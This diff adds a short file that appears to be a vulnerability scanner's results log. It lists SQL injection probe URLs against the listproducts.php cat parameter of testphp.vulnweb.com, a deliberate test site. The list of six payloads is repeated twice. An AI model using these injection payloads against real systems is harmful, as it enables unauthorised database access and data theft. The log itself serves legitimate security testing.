@@ -1,0 +1,12 @@
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1'
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1"
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1' OR '1'='1
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1' OR 1=1--
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1';--
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1' OR 'a'='a
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1'
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1"
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1' OR '1'='1
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1' OR 1=1--
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1';--
+Vulnerable URL: http://testphp.vulnweb.com/listproducts.php?cat=1' OR 'a'='a
